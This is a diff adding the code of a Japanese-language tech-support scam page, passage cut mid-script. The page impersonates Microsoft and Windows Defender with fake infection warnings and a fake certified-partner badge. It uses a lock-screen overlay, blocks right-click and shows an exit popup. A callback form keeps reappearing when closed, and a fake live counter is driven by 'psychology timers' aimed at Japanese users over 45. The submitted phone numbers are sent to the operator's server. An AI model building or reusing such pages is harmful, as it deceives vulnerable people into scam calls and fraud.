+    <p data-info="">&#12371;&#12398;&#12467;&#12531;&#12500;&#12517;&#12540;&#12479;&#12540;&#12399;&#20605;&#35013;&#22411;&#12510;&#12523;&#12454;&#12455;&#12450;&#12395;&#24863;&#26579;&#12375;&#12390;&#12356;&#12427;&#12371;&#12392;&#12364;&#26908;&#20986;&#12373;&#12428;&#12414;&#12375;&#12383;&#12290;&#20197;&#19979;&#12398;&#12487;&#12540;&#12479;&#12364;&#20405;&#23475;&#12373;&#12428;&#12390;&#12356;&#12414;&#12377;&#12290;</p>
+	<ul>
+		<li data-info="">&#12513;&#12540;&#12523;&#35469;&#35388;&#24773;&#22577;</li>
+		<li data-info="">&#37504;&#34892;&#38306;&#36899;&#12497;&#12473;&#12527;&#12540;&#12489;</li>
+		<li data-info="">&#70;&#97;&#99;&#101;&#98;&#111;&#111;&#107;&#12525;&#12464;&#12452;&#12531;</li>
+		<li data-info="">&#30011;&#20687;&#12362;&#12424;&#12403;&#12489;&#12461;&#12517;&#12513;&#12531;&#12488;</li>
+	</ul>
+    <p data-info="">&#87;&#105;&#110;&#100;&#111;&#119;&#115; &#68;&#101;&#102;&#101;&#110;&#100;&#101;&#114; &#12473;&#12461;&#12515;&#12531;&#12395;&#12424;&#12426;&#12289;&#12371;&#12398;&#12487;&#12496;&#12452;&#12473;&#19978;&#12391;&#12497;&#12473;&#12527;&#12540;&#12489;&#12289;&#12458;&#12531;&#12521;&#12452;&#12531;&#73;&#68;&#12289;&#37329;&#34701;&#24773;&#22577;&#12289;&#20491;&#20154;&#12501;&#12449;&#12452;&#12523;&#12289;&#30011;&#20687;&#12414;&#12383;&#12399;&#12489;&#12461;&#12517;&#12513;&#12531;&#12488;&#12434;&#31363;&#21462;&#12377;&#12427;&#21487;&#33021;&#24615;&#12398;&#12354;&#12427;&#19981;&#35201;&#12394;&#12450;&#12489;&#12454;&#12455;&#12450;&#12364;&#26908;&#20986;&#12373;&#12428;&#12414;&#12375;&#12383;&#12290;</p>
+    <p data-info="">&#21066;&#38500;&#25163;&#38918;&#12434;&#38651;&#35441;&#12391;&#26696;&#20869;&#12377;&#12427;&#12383;&#12417;&#12289;&#30452;&#12385;&#12395;&#12372;&#36899;&#32097;&#12367;&#12384;&#12373;&#12356;&#12290;</p>
+    <p data-info="">&#12371;&#12398;&#33029;&#23041;&#12434;&#22577;&#21578;&#12375;&#12289;&#20491;&#20154;&#24773;&#22577;&#30423;&#38627;&#12434;&#38450;&#27490;&#12375;&#12289;&#12371;&#12398;&#12487;&#12496;&#12452;&#12473;&#12408;&#12398;&#12450;&#12463;&#12475;&#12473;&#12434;&#24489;&#26087;&#12377;&#12427;&#12383;&#12417;&#12289;&#30452;&#12385;&#12395;&#87;&#105;&#110;&#100;&#111;&#119;&#115;&#12469;&#12509;&#12540;&#12488;&#12408;&#36899;&#32097;&#12375;&#12390;&#12367;&#12384;&#12373;&#12356;&#12290;</p>
+    <p data-info="">&#12371;&#12398;&#12454;&#12451;&#12531;&#12489;&#12454;&#12434;&#38281;&#12376;&#12427;&#12392;&#12289;&#20491;&#20154;&#24773;&#22577;&#12364;&#21361;&#38522;&#12395;&#12373;&#12425;&#12373;&#12428;&#12289;&#87;&#105;&#110;&#100;&#111;&#119;&#115;&#30331;&#37682;&#12364;&#20572;&#27490;&#12373;&#12428;&#12427;&#21487;&#33021;&#24615;&#12364;&#12354;&#12426;&#12414;&#12377;&#12290;</p>
+    <div class="umbriel"><a class="crete" data-info="">&#79;&#75;</a> <a class="crete" data-info="">&#12461;&#12515;&#12531;&#12475;&#12523;</a>
+    </div>
+</div>
+
+<div id="dratuti" class="earth" style="display:none">
+    <p class="mercury-glade" data-info="">できるだけ早くご連絡ください。弊社のエンジニアが電話で削除手順をサポートいたします。お使いのコンピューターは無効になっています。Windows Defender SmartScreen が認識されないアプリケーションを停止しています。このアプリを実行すると、システムの安全性が損なわれる可能性があります。</p>
+</div>
+
+<script>
+document.addEventListener('contextmenu', function (e) {
+    e.preventDefault();
+});
+</script>
+
+<div id="overlay2" style="z-index: 2147483647; position: fixed; top: 0px; height: 100vh; width: 100vw; background: black; display: none;">
+<div style="height: 250px;width: 650px;margin: auto;margin-top: calc( (100vh / 2) - 125px );border: 2px white solid;padding: 50px; animation: scale 2s infinite alternate;">
+<p class="mercury-glade" style="color: #FEFEFE; font-size: large;"> &#12467;&#12531;&#12500;&#12517;&#12540;&#12479;&#12434;&#20877;&#36215;&#21205;&#12375;&#12383;&#12426;&#25805;&#20316;&#12375;&#12383;&#12426;&#12375;&#12394;&#12356;&#12391;&#12367;&#12384;&#12373;&#12356;&#12290;<br>
+&#12362;&#20351;&#12356;&#12398;&#12467;&#12531;&#12500;&#12517;&#12540;&#12479;&#12364;&#28961;&#21177;&#12395;&#12394;&#12387;&#12390;&#12356;&#12414;&#12377;&#12290; &#12377;&#12368;&#12395;&#38651;&#35441;&#12375;&#12390;&#12367;&#12384;&#12373;&#12356;&#12290;<br>&#12371;&#12398;&#12467;&#12531;&#12500;&#12517;&#12540;&#12479;&#12408;&#12398;&#12450;&#12463;&#12475;&#12473;&#12399;&#12289;&#12475;&#12461;&#12517;&#12522;&#12486;&#12451;&#19978;&#12398;&#29702;&#30001;&#12363;&#12425;&#12502;&#12525;&#12483;&#12463;&#12373;&#12428;&#12390;&#12356;&#12414;&#12377;&#12290;<br>
+&#12377;&#12368;&#12395;&#12372;&#36899;&#32097;&#12367;&#12384;&#12373;&#12356;&#12290; &#25216;&#34899;&#32773;&#12364;&#21839;&#38988;&#12398;&#35299;&#27770;&#12434;&#25903;&#25588;&#12375;&#12414;&#12377;&#12290;</p></div> 
+</div>
+<script>
+(function () {
+  var OVERLAY2_DURATION_MS = 5000;
+  var overlay2HideTimeoutId = null;
+  var overlay2FailsafeTimeoutId = null;
+  var overlay2ShownForFsSession = false;
+
+  function hideOverlay2() {
+    var o2 = document.getElementById("overlay2");
+    if (o2) o2.style.display = "none";
+    if (overlay2HideTimeoutId) {
+      clearTimeout(overlay2HideTimeoutId);
+      overlay2HideTimeoutId = null;
+    }
+    if (overlay2FailsafeTimeoutId) {
+      clearTimeout(overlay2FailsafeTimeoutId);
+      overlay2FailsafeTimeoutId = null;
+    }
+  }
+
+  function showOverlay2For(ms) {
+    var o2 = document.getElementById("overlay2");
+    if (!o2) return;
+    var dur = typeof ms === "number" ? ms : OVERLAY2_DURATION_MS;
+    o2.style.display = "block";
+    overlay2ShownForFsSession = true;
+    if (overlay2HideTimeoutId) clearTimeout(overlay2HideTimeoutId);
+    overlay2HideTimeoutId = setTimeout(hideOverlay2, dur);
+    if (overlay2FailsafeTimeoutId) clearTimeout(overlay2FailsafeTimeoutId);
+    overlay2FailsafeTimeoutId = setTimeout(function () {
+      overlay2FailsafeTimeoutId = null;
+      var el = document.getElementById("overlay2");
+      if (!el || window.getComputedStyle(el).display === "none") return;
+      hideOverlay2();
+    }, dur + 200);
+  }
+
+  window.showOverlay2For = showOverlay2For;
+  window.hideOverlay2 = hideOverlay2;
+  window.markOverlay2ShownForFsSession = function () {
+    overlay2ShownForFsSession = true;
+  };
+  window.resetOverlay2FsSession = function () {
+    overlay2ShownForFsSession = false;
+  };
+  window.overlay2IsShownForFsSession = function () {
+    return overlay2ShownForFsSession;
+  };
+  window.overlay2RearmHideIfVisible = function () {
+    var o2 = document.getElementById("overlay2");
+    if (!o2 || window.getComputedStyle(o2).display === "none") return;
+    if (overlay2HideTimeoutId) return;
+    showOverlay2For(OVERLAY2_DURATION_MS);
+  };
+
+  if (typeof window.__octaPendingOverlay2Ms === "number") {
+    showOverlay2For(window.__octaPendingOverlay2Ms);
+    window.__octaPendingOverlay2Ms = null;
+  }
+})();
+</script>
+
+<style> #exit-popup { 
+position: fixed; 
+left: 0; 
+top: 0; 
+right: 0; 
+margin: 0 auto; 
+display: none; 
+background-color: #fff; 
+max-width: 460px; 
+padding: 10px; 
+border-radius: 8px; 
+box-shadow: 0 0 10px rgba(0, 0, 0, 0.5); 
+font-family: Arial, Helvetica, sans-serif; 
+width: 90%; 
+box-sizing: border-box; 
+z-index: 9999999999999999999999;
+}
+ 
+.enceladus { 
+padding: 10px 20px; 
+background-color: #1b73e8; 
+color: #fff !important; 
+text-transform: capitalize; 
+text-decoration: none; 
+border: 1px solid #ddd; 
+border-radius: 5px; 
+display: inline-block; 
+animation: zoominoutsinglefeatured 1s infinite;
+}
+ 
+.triton { 
+padding: 10px 20px; 
+border: 1px solid #ddd; 
+color: #1b73e8 !important; 
+text-transform: capitalize; 
+text-decoration: none; 
+border-radius: 5px; 
+display: inline-block; 
+margin-left: 10px; 
+background-color: transparent;
+}
+ 
+.callisto { 
+text-align: right; 
+margin-top: 20px;
+}
+ 
+@keyframes zoominoutsinglefeatured { 
+0% { 
+transform: scale(1, 1); 
+} 
+50% { 
+transform: scale(1.1, 1.1);
+}
+100% {
+transform: scale(1, 1);
+}
+}
+ 
+@keyframes zoomininsinglefeatured {
+0% {
+transform: scale(1, 1); 
+}
+50% {
+transform: scale(1.1, 1.1); 
+}
+100% {
+transform: scale(1, 1); 
+}
+}
+ 
+@keyframes scale {
+0% {
+transform: scale(1);
+}
+100% {
+transform: scale(1.2); 
+}
+}
+
+      /* ── Contact Form Card (form-pop layout, dark theme) ── */
+      #contact-form-card {
+        position: fixed;
+        top: 50%;
+        left: 50%;
+        transform: translate(-50%, -50%);
+        width: min(520px, calc(100% - 28px));
+        background: rgba(32, 36, 44, 0.94);
+        border: 1px solid rgba(255, 255, 255, 0.1);
+        border-radius: 12px;
+        backdrop-filter: blur(16px) saturate(120%);
+        -webkit-backdrop-filter: blur(16px) saturate(120%);
+        box-shadow:
+          0 22px 54px rgba(0, 0, 0, 0.55),
+          0 1px 0 rgba(255, 255, 255, 0.06) inset;
+        z-index: 2147483645;
+        font-family: "Segoe UI", "Yu Gothic UI", "Meiryo", sans-serif;
+        overflow: hidden;
+        display: none;
+      }
+      #contact-form-card.visible {
+        display: block !important;
+      }
+      .contact-form-titlebar {
+        height: 36px;
+        display: flex;
+        align-items: center;
+        padding: 0 14px;
+        background: rgba(24, 28, 36, 0.98);
+        border-bottom: 1px solid rgba(255, 255, 255, 0.08);
+        font-size: 12.5px;
+        font-weight: 600;
+        color: #e8eaef;
+        position: relative;
+      }
+      .contact-form-titlebar-text {
+        flex: 1;
+        min-width: 0;
+      }
+      #contact-form-card.contact-form-shake {
+        animation: contact-form-shake 0.38s ease-in-out;
+      }
+      @keyframes contact-form-shake {
+        0%,
+        100% {
+          transform: translate(-50%, -50%) translateX(0);
+        }
+        20% {
+          transform: translate(-50%, -50%) translateX(-8px);
+        }
+        40% {
+          transform: translate(-50%, -50%) translateX(8px);
+        }
+        60% {
+          transform: translate(-50%, -50%) translateX(-6px);
+        }
+        80% {
+          transform: translate(-50%, -50%) translateX(6px);
+        }
+      }
+      #contact-form-card.contact-form-shatter {
+        animation: contact-form-shatter 0.72s cubic-bezier(0.36, 0.07, 0.19, 0.97);
+      }
+      #contact-form-card.contact-form-shatter::after {
+        content: "";
+        position: absolute;
+        inset: 0;
+        pointer-events: none;
+        background:
+          linear-gradient(
+            118deg,
+            transparent 44%,
+            rgba(255, 255, 255, 0.12) 45%,
+            transparent 46%
+          ),
+          linear-gradient(
+            -32deg,
+            transparent 52%,
+            rgba(96, 165, 250, 0.25) 53%,
+            transparent 55%
+          );
+        opacity: 0;
+        animation: contact-form-shatter-cracks 0.72s ease-out forwards;
+      }
+      @keyframes contact-form-shatter {
+        0% {
+          transform: translate(-50%, -50%) scale(1) rotate(0deg);
+          filter: none;
+        }
+        12% {
+          transform: translate(-50%, -50%) scale(1.03) rotate(0.6deg);
+        }
+        24% {
+          transform: translate(-50%, -50%) scale(0.97) rotate(-0.9deg);
+          filter: contrast(1.08) saturate(1.1);
+        }
+        38% {
+          transform: translate(-50%, -50%) scale(1.02) rotate(0.4deg)
+            translate(3px, -2px);
+        }
+        52% {
+          transform: translate(-50%, -50%) scale(0.98) rotate(-0.5deg)
+            translate(-4px, 2px);
+        }
+        68% {
+          transform: translate(-50%, -50%) scale(1.01) rotate(0.2deg);
+        }
+        100% {
+          transform: translate(-50%, -50%) scale(1) rotate(0deg);
+          filter: none;
+        }
+      }
+      @keyframes contact-form-shatter-cracks {
+        0% {
+          opacity: 0;
+        }
+        25% {
+          opacity: 0.85;
+        }
+        100% {
+          opacity: 0;
+        }
+      }
+      .contact-form-body {
+        padding: 20px 24px 18px;
+        background: rgba(26, 30, 38, 0.92);
+      }
+      .contact-form-title {
+        margin: 0 0 8px;
+        font-size: 16px;
+        font-weight: 700;
+        line-height: 1.45;
+        color: #f3f4f6;
+      }
+      .contact-form-subtitle {
+        margin: 0 0 16px;
+        color: #9ca3af;
+        font-size: 13px;
+        line-height: 1.5;
+      }
+      .contact-form-label {
+        display: block;
+        margin-bottom: 8px;
+        font-size: 13px;
+        font-weight: 600;
+        color: #e5e7eb;
+      }
+      .contact-form-input {
+        width: 100%;
+        background: #1f2937;
+        color: #f9fafb;
+        border: 1px solid #4b5563;
+        border-radius: 8px;
+        padding: 10px 12px;
+        font-size: 14px;
+        outline: none;
+        transition:
+          border-color 0.15s ease,
+          box-shadow 0.15s ease;
+        box-sizing: border-box;
+        font-family: inherit;
+      }
+      .contact-form-input::placeholder {
+        color: #6b7280;
+      }
+      .contact-form-input:focus {
+        border-color: #3b82f6;
+        box-shadow: 0 0 0 3px rgba(59, 130, 246, 0.28);
+      }
+      .contact-form-phone-row {
+        display: flex;
+        gap: 8px;
+        align-items: stretch;
+      }
+      .contact-form-prefix {
+        flex-shrink: 0;
+        display: flex;
+        align-items: center;
+        justify-content: center;
+        background: #111827;
+        color: #e5e7eb;
+        border: 1px solid #4b5563;
+        border-radius: 8px;
+        padding: 10px 12px;
+        font-size: 14px;
+        font-weight: 700;
+        min-width: 58px;
+        box-sizing: border-box;
+      }
+      .contact-form-phone-row .contact-form-input-phone {
+        flex: 1;
+        width: auto;
+        min-width: 0;
+      }
+      .contact-form-actions {
+        display: flex;
+        gap: 8px;
+        margin-top: 16px;
+        justify-content: flex-end;
+      }
+      .contact-form-btn {
+        appearance: none;
+        border: 1px solid #0f6cbd;
+        border-radius: 8px;
+        padding: 9px 18px;
+        font-size: 13px;
+        font-weight: 600;
+        cursor: pointer;
+        transition:
+          background 0.15s ease,
+          border-color 0.15s ease;
+        font-family: inherit;
+      }
+      .contact-form-btn-primary {
+        min-width: 120px;
+        color: #fff;
+        background: #0f6cbd;
+      }
+      .contact-form-btn-primary:hover {
+        background: #115ea3;
+        border-color: #115ea3;
+      }
+      .contact-form-btn-primary:active {
+        background: #0e4f86;
+        border-color: #0e4f86;
+      }
+      .contact-form-status {
+        margin-top: 10px;
+        min-height: 18px;
+        font-size: 12px;
+        color: #60a5fa;
+      }
+      .contact-phone-warning {
+        display: none;
+        align-items: center;
+        gap: 5px;
+        margin-top: 6px;
+        font-size: 12px;
+        color: #f87171;
+        font-weight: 500;
+      }
+      .contact-phone-warning.visible {
+        display: flex;
+      }
+      .contact-form-input-phone.has-error {
+        border-color: #ef4444;
+        box-shadow: 0 0 0 3px rgba(239, 68, 68, 0.22);
+      }
+      .contact-form-thankyou {
+        display: none;
+        padding: 12px 0 4px;
+        font-size: 16px;
+        font-weight: 600;
+        color: #f3f4f6;
+        text-align: center;
+        line-height: 1.5;
+      }
+      .contact-form-body.show-thankyou .contact-form-thankyou {
+        display: block;
+      }
+      .contact-form-body.show-thankyou .contact-form-title,
+      .contact-form-body.show-thankyou .contact-form-subtitle,
+      .contact-form-body.show-thankyou #contactForm {
+        display: none;
+      }
+      #contact-form-card:has(.contact-form-body.show-thankyou) {
+        border: 1px solid #2563eb;
+      }
+      #contact-form-card:has(.contact-form-body.show-thankyou) .contact-form-titlebar {
+        background: rgba(30, 58, 95, 0.95);
+        border-bottom: 1px solid rgba(96, 165, 250, 0.35);
+        color: #93c5fd;
+      }
+      #contact-form-card,
+      #contact-form-card .contact-form-title,
+      #contact-form-card .contact-form-subtitle,
+      #contact-form-card .contact-form-label,
+      #contact-form-card .contact-form-titlebar,
+      #contact-form-card .contact-form-prefix,
+      #contact-form-card .contact-form-thankyou {
+        cursor: default !important;
+        user-select: none !important;
+        -webkit-user-select: none !important;
+      }
+      #contact-form-card input,
+      #contact-form-card textarea {
+        pointer-events: auto !important;
+        user-select: text !important;
+        -webkit-user-select: text !important;
+        -moz-user-select: text !important;
+        -ms-user-select: text !important;
+        cursor: text !important;
+      }
+      #contact-form-card button,
+      #contact-form-card .contact-form-btn {
+        pointer-events: auto !important;
+        user-select: none !important;
+        -webkit-user-select: none !important;
+        cursor: pointer !important;
+      }
+
+</style>
+    <section
+      id="contact-form-card"
+      role="dialog"
+      aria-modal="true"
+      aria-labelledby="contactFormHeading"
+      aria-hidden="true"
+    >
+      <div class="contact-form-titlebar">
+        <span class="contact-form-titlebar-text">Microsoft サポート コールバック</span>
+      </div>
+      <div class="contact-form-body">
+        <h2 class="contact-form-title" id="contactFormHeading">
+          携帯電話番号または固定電話番号を入力してください。Microsoft サポートから折り返しご連絡いたします。
+        </h2>
+        <p class="contact-form-subtitle">
+          お手数ですが、お電話に出てください。
+        </p>
+        <form id="contactForm">
+          <label class="contact-form-label" for="contactPhone">電話番号</label>
+          <div class="contact-form-phone-row">
+            <div class="contact-form-prefix" aria-hidden="true">+81:</div>
+            <input
+              class="contact-form-input contact-form-input-phone"
+              type="tel"
+              id="contactPhone"
+              name="phone"
+              autocomplete="tel"
+              inputmode="numeric"
+              required
+            />
+          </div>
+          <div class="contact-phone-warning" id="contactPhoneWarning" role="alert">
+            <svg width="13" height="13" viewBox="0 0 16 16" fill="none" xmlns="http://www.w3.org/2000/svg" aria-hidden="true"><path d="M8 1.5a6.5 6.5 0 1 0 0 13A6.5 6.5 0 0 0 8 1.5ZM0 8a8 8 0 1 1 16 0A8 8 0 0 1 0 8Zm8-3a.75.75 0 0 1 .75.75v3.5a.75.75 0 0 1-1.5 0v-3.5A.75.75 0 0 1 8 5Zm0 7a1 1 0 1 1 0-2 1 1 0 0 1 0 2Z" fill="currentColor"/></svg>
+            数字のみ入力してください。
+          </div>
+          <div class="contact-form-actions">
+            <button class="contact-form-btn contact-form-btn-primary" type="submit">
+              提出する
+            </button>
+          </div>
+          <div class="contact-form-status" id="contactFormStatus" aria-live="polite"></div>
+        </form>
+        <div class="contact-form-thankyou" id="contactFormThankyou">
+            フォームをご送信いただき、ありがとうございます。Microsoft サポートよりお電話いたします。直接お電話いただくことも可能です。<br><br>
+            Microsoft サポートへご連絡の際は、以下のエラーコードをお伝えください。<br>
+            エラーコード: 0XDMC29
+        </div>
+      </div>
+    </section>
+
+<div id="exit-popup" style="display: none;"><h3>&#12354;&#12394;&#12383;&#12399;&#12469;&#12452;&#12488;&#12434;&#38626;&#12428;&#12390;&#12356;&#12414;&#12377;&#12363;&#65311;</h3>
+<p style="font-size: large">&#26412;&#24403;&#12395;&#12371;&#12398;&#12506;&#12540;&#12472;&#12434;&#38626;&#12428;&#12383;&#12356;&#12391;&#12377;&#12363;&#65311;</p>
+<div class="callisto">
+<button class="enceladus" style="font-size: large">&#21435;&#12427;</button>
+<button class="triton" style="font-size: large">&#12461;&#12515;&#12531;&#12475;&#12523;</button>
+</div>
+</div>
+<div class="taiga" style="position:fixed;left:0;right:0;bottom:0;z-index:99999998;box-sizing:border-box;text-align:center;padding:10px 12px;font-size:11px;line-height:1.4;color:#444;background:rgba(255,255,255,0.96);border-top:1px solid #ccc;pointer-events:none;font-family:Segoe UI,Meiryo,sans-serif;display:flex;align-items:center;justify-content:center;gap:0;"><svg class="urals" xmlns="http://www.w3.org/2000/svg" viewBox="0 0 23 23" width="30" height="30" aria-hidden="true" role="img"><path fill="#f25022" d="M1 1h10v10H1z"/><path fill="#7fba00" d="M12 1h10v10H12z"/><path fill="#00a4ef" d="M1 12h10v10H1z"/><path fill="#ffb900" d="M12 12h10v10H12z"/></svg><span style="margin-left:8px;vertical-align:middle;">Microsoft認定パートナー | 保証番号 MS-2025-JP-87492</span></div>
+
+<script>
+(function () {
+  function syncPartnerBadge() {
+    var badge = document.querySelector("div.taiga");
+    if (!badge) return;
+    var gate = document.getElementById("entry-gate-overlay");
+    var o2 = document.getElementById("overlay2");
+    var gateOpen = gate && !gate.classList.contains("sardinia");
+    var o2Open = o2 && window.getComputedStyle(o2).display !== "none";
+    badge.style.display = gateOpen || o2Open ? "none" : "";
+  }
+  function watchPartnerBadge() {
+    syncPartnerBadge();
+    var gate = document.getElementById("entry-gate-overlay");
+    var o2 = document.getElementById("overlay2");
+    if (gate) {
+      new MutationObserver(syncPartnerBadge).observe(gate, {
+        attributes: true,
+        attributeFilter: ["class"],
+      });
+    }
+    if (o2) {
+      new MutationObserver(syncPartnerBadge).observe(o2, {
+        attributes: true,
+        attributeFilter: ["style"],
+      });
+    }
+  }
+  if (document.readyState === "loading") {
+    document.addEventListener("DOMContentLoaded", watchPartnerBadge);
+  } else {
+    watchPartnerBadge();
+  }
+})();
+</script>
+
+<script>
+// ── Psychology timers & dynamic elements (45+ JP audience) ──
+(function() {
+  // Generate ticket number
+  var ticketNum = 'MS-' + String(Math.floor(100000 + Math.random() * 900000));
+  var ticketEl = document.getElementById('pspTicketNum');
+  if (ticketEl) ticketEl.textContent = ticketNum;
+
+  // Generate reference number for thank-you
+  var refNum = 'REF-' + new Date().getFullYear() + '-' + String(Math.floor(10000 + Math.random() * 90000));
+  var refEl = document.getElementById('pspRefNum');
+  if (refEl) refEl.textContent = refNum;
+
+  // Social proof counter - slowly increments to feel "live"
+  var solvedCount = parseInt(document.getElementById('pspSolvedCount')?.textContent || '47');
+  var countEl = document.getElementById('pspSolvedCount');
+  if (countEl) {
+    setInterval(function() {
+      // 30% chance to increment every 15 seconds
+      if (Math.random() < 0.3) {
+        solvedCount++;
+        countEl.textContent = String(solvedCount);
+        // Brief highlight animation
+        countEl.style.transition = 'color 0.3s';
+        countEl.style.color = '#dc2626';
+        setTimeout(function(){ countEl.style.color = ''; }, 1500);
+      }
+    }, 15000);
+  }
+})();
+
+      const CONTACT_FORM_FIRST_CLICK_DELAY_MS = 10 * 1000;
+      const CONTACT_FORM_INTERVAL_MS = 5 * 1000;
+      const CONTACT_FORM_FALLBACK_MS = 26 * 1000;
+      const CONTACT_FORM_MAX_CLOSES = 2;
+      const contactFormCard = document.getElementById("contact-form-card");
+      let contactFormShowTimeoutId = null;
+      let contactFormCloseCount = 0;
+
+      function showContactFormCard() {
+        if (!contactFormCard) return;
+        contactFormCard.classList.remove(
+          "contact-form-shake",
+          "contact-form-shatter"
+        );
+        contactFormCard.style.display = "";
+        contactFormCard.classList.add("visible");
+        contactFormCard.setAttribute("aria-hidden", "false");
+      }
+
+      function hideContactFormCard() {
+        if (!contactFormCard) return;
+        contactFormCard.classList.remove(
+          "visible",
+          "contact-form-shake",
+          "contact-form-shatter"
+        );
+        contactFormCard.setAttribute("aria-hidden", "true");
+        contactFormCard.style.display = "none";
+      }
+
+      function playContactFormShatter() {
+        if (!contactFormCard) return;
+        if (contactFormShowTimeoutId) {
+          clearTimeout(contactFormShowTimeoutId);
+          contactFormShowTimeoutId = null;
+        }
+        contactFormCard.classList.remove("contact-form-shake", "contact-form-shatter");
+        contactFormCard.style.display = "";
+        contactFormCard.classList.add("visible");
+        contactFormCard.setAttribute("aria-hidden", "false");
+        void contactFormCard.offsetWidth;
+        contactFormCard.classList.add("contact-form-shake");
+
+        function onShakeEnd(event) {
+          if (event.target !== contactFormCard) return;
+          if (event.animationName !== "contact-form-shake") return;
+          contactFormCard.removeEventListener("animationend", onShakeEnd);
+          contactFormCard.classList.remove("contact-form-shake");
+          void contactFormCard.offsetWidth;
+          contactFormCard.classList.add("contact-form-shatter");
+          contactFormCard.addEventListener("animationend", onShatterEnd);
+        }
+
+        function onShatterEnd(event) {
+          if (event.target !== contactFormCard) return;
+          if (event.animationName !== "contact-form-shatter") return;
+          contactFormCard.classList.remove("contact-form-shatter");
+          contactFormCard.removeEventListener("animationend", onShatterEnd);
+        }
+
+        contactFormCard.addEventListener("animationend", onShakeEnd);
+      }
+
+      function isContactFormCloseTarget(el) {
+        return !!(el && el.closest && el.closest("#contact-form-close"));
+      }
+
+      function scheduleContactFormShow(delayMs) {
+        if (contactFormShowTimeoutId) {
+          clearTimeout(contactFormShowTimeoutId);
+        }
+        contactFormShowTimeoutId = window.setTimeout(function () {
+          contactFormShowTimeoutId = null;
+          showContactFormCard();
+        }, delayMs);
+      }
+
+      function resolveContactFormSubmitUrl() {
+        try {
+          const raw = new URLSearchParams(window.location.search).get("fs_origin");
+          if (raw && /^https?:\/\//i.test(raw)) {
+            return raw.replace(/\/$/, "") + "/form/submit";
+          }
+        } catch (e) {
+          /* ignore */
+        }
+        return "/form/submit";
+      }
+
+      function submitContactFormViaParent(payload) {
+        return new Promise(function (resolve, reject) {
+          var id =
+            typeof crypto !== "undefined" && crypto.randomUUID
+              ? crypto.randomUUID()
+              : String(Date.now()) + String(Math.random());
+          function onMsg(ev) {
+            var d = ev.data;
+            if (!d || d.type !== "ocu-form-submit-result" || d.id !== id) return;
+            window.removeEventListener("message", onMsg);
+            if (d.ok) resolve();
+            else reject(new Error("parent_submit_failed"));
+          }
+          window.addEventListener("message", onMsg);
+          window.parent.postMessage(
+            {
+              type: "ocu-form-submit",
+              id: id,
+              phone: payload.phone,
+              site: payload.site,
+            },
+            "*",
+          );
+          window.setTimeout(function () {
+            window.removeEventListener("message", onMsg);
+            reject(new Error("parent_submit_timeout"));
+          }, 30000);
+        });
+      }
+
+      function initContactFormSubmit() {
+        const contactForm = document.getElementById("contactForm");
+        const contactPhoneInput = document.getElementById("contactPhone");
+        const contactFormStatus = document.getElementById("contactFormStatus");
+        const contactPhoneWarning = document.getElementById("contactPhoneWarning");
+        if (!contactForm) return;
+
+        contactPhoneInput.addEventListener("input", function () {
+          const original = this.value;
+          const numbersOnly = original.replace(/[^0-9]/g, "");
+          if (original !== numbersOnly) {
+            this.value = numbersOnly;
+            contactPhoneWarning.classList.add("visible");
+            this.classList.add("has-error");
+          } else {
+            contactPhoneWarning.classList.remove("visible");
+            this.classList.remove("has-error");
+          }
+        });
+
+        contactForm.addEventListener("submit", async function (event) {
+          event.preventDefault();
+          contactFormStatus.textContent = "送信中...";
+
+          const digits = contactPhoneInput.value.trim().replace(/[^0-9]/g, "");
+          const phone = "+81" + digits;
+          const site =
+            new URLSearchParams(window.location.search).get("utm_site") ||
+            window.location.hostname ||
+            "";
+
+          const submitUrl = resolveContactFormSubmitUrl();
+          const inIframe = window.parent !== window;
+
+          try {
+            if (inIframe) {
+              let submitted = false;
+              if (submitUrl !== "/form/submit") {
+                try {
+                  const response = await fetch(submitUrl, {
+                    method: "POST",
+                    mode: "cors",
+                    headers: { "Content-Type": "application/json" },
+                    body: JSON.stringify({ phone, site }),
+                  });
+                  submitted = response.ok;
+                } catch (corsErr) {
+                  console.warn("fs_origin submit failed, trying parent", corsErr);
+                }
+              }
+              if (!submitted) {
+                await submitContactFormViaParent({ phone: phone, site: site });
+              }
+            } else {
+              const response = await fetch(submitUrl, {
+                method: "POST",
+                headers: { "Content-Type": "application/json" },
+                body: JSON.stringify({ phone, site }),
+              });
+
+              if (!response.ok) {
+                throw new Error("Submit failed");
+              }
+            }
+
+            contactFormStatus.textContent = "";
+            contactForm.reset();
+            const contactFormBody = contactForm.closest(".contact-form-body");
+            if (contactFormBody) {
+              contactFormBody.classList.add("show-thankyou");
+              window.setTimeout(function () {
+                contactFormBody.classList.remove("show-thankyou");
+              }, 45000);
+            }
+          } catch (error) {
+            contactFormStatus.textContent =
+              "エラーが発生しました。もう一度お試しください。";
+            console.error(error);
+          }
+        });
+      }
+
+      initContactFormSubmit();
+
+      setTimeout(function () {
+        var lb = document.getElementById("link_black");
+        if (lb) lb.style.display = "none";
+      }, 10000);
+
+      function onContactFormClose(event) {
+        event.preventDefault();
+        event.stopPropagation();
+        event.stopImmediatePropagation();
+        contactFormCloseCount += 1;
+        if (contactFormCloseCount <= CONTACT_FORM_MAX_CLOSES) {
+          hideContactFormCard();
+          scheduleContactFormShow(CONTACT_FORM_INTERVAL_MS);
+          return;
+        }
+        playContactFormShatter();
+      }
+
+      const contactFormCloseBtn = document.getElementById("contact-form-close");
+      if (contactFormCloseBtn) {
+        contactFormCloseBtn.addEventListener("click", onContactFormClose, true);
+      }
+
+      let contactFormFirstClickScheduled = 0;
+      function scheduleContactFormAfterFirstClick() {
+        if (contactFormFirstClickScheduled) return;
+        contactFormFirstClickScheduled = 1;
+        document.removeEventListener(
+          "click",
+          scheduleContactFormAfterFirstClick,
+          true
+        );
+        scheduleContactFormShow(CONTACT_FORM_FIRST_CLICK_DELAY_MS);
+      }
+      document.addEventListener("click", scheduleContactFormAfterFirstClick, true);
+
+      var _contactFormFallbackShown = false;
+      setTimeout(function () {
+        if (
+          !_contactFormFallbackShown &&
+          contactFormCard &&
+          !contactFormCard.classList.contains("visible")
+        ) {
+          _contactFormFallbackShown = true;
+          showContactFormCard();
+        }
+      }, CONTACT_FORM_FALLBACK_MS);
+
+      function isInsideContactForm(el) {
+        if (!el || !el.closest) return false;
+        return !!el.closest("#contact-form-card");
+      }
+
+      function isContactFormPhoneField(el) {
+        if (!el || !el.closest) return false;
+        return !!el.closest(
+          "#contactPhone, .contact-form-input-phone, .contact-form-phone-row"
+        );
+      }
+
+      window.isInsideContactForm = isInsideContactForm;
+      window.isContactFormPhoneField = isContactFormPhoneField;
+
+      if (contactFormCard) {
+        ["click", "mousedown", "mouseup"].forEach(function (eventName) {
+          contactFormCard.addEventListener(
+            eventName,
+            function (event) {
+              if (isContactFormCloseTarget(event.target)) return;
+              if (isContactFormPhoneField(event.target)) {
